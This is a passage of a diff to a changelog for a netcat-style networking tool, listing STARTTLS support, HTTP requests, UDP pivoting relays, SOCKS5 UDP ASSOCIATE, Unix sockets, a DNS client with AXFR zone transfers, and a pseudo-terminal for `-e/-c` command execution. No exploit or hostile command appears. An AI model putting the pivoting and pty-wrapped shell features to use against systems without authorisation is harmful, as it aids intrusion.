+    (SMTP `EHLO` + `STARTTLS`, IMAP `a001 STARTTLS`, POP3 `STLS`, LDAP StartTLS extended request
+    with BER parsing) before the TLS handshake; `--ssl-*` options apply and `--ssl` is implied.
+  * HTTP request mode: Basic auth (`--user user:pass`), cookies (`--cookie name=value` /
+    `--cookie @file` sent, `--cookie-jar <file>` written from `Set-Cookie`, `Max-Age=0` deletes)
+    and multipart uploads (`-F/--form name=value` / `name=@file`, streamed, default POST).
+  * UDP pivoting: `-u --jn-forward <local>=<host>:<port>` relays datagrams (one upstream socket
+    per client session, `-m`/`-i`/`--allow`/`-s`/`-I`/`-O` apply); the SOCKS5 proxy server now
+    implements `UDP ASSOCIATE` (ephemeral relay port, standard datagram header, replies with the
+    source address, association closed with the control connection or `-i`).
+  * Unix domain sockets (`-U/--unixsock`): client and `-lU` server over `SocketChannel`/`ServerSocketChannel`
+    (handlers, `-k`/`-m`, `--jn-send`/`--jn-receive`, sinks; socket file removed on close).
+  * DNS queries (`--jn-dns A|AAAA|MX|TXT|NS|PTR|SOA|CNAME|ANY|AXFR <name...>` with
+    `--jn-dns-server host[:port]`): own wire codec (name compression, TXT/MX/SOA/... rendering),
+    UDP with TCP retry on truncation, AXFR over TCP, system resolver discovery
+    (`/etc/resolv.conf`, Windows registry through `reg.exe`), `-o` output file.
+  * Pseudo-terminal for `-e/-c` (`--jn-pty`): wraps the command in the OS `script` utility on Unix
+    (util-linux `script -qec`, BSD `script -q /dev/null`), rejected on Windows; profile keys
+    `startTls`, `unixSocket`, `pty`, `dns`, `dnsServer`.
 * `v2.3.4` — local file hexdump and CLI/config cleanup: `--jn-hexdump [file]` dumps one file or
   stdin (16 bytes per line, 8-digit offset, ASCII column on the left, hex bytes on the right,
   stdout or `-o` with `--append-output`, profile key `hexdump=true`, network options rejected) in
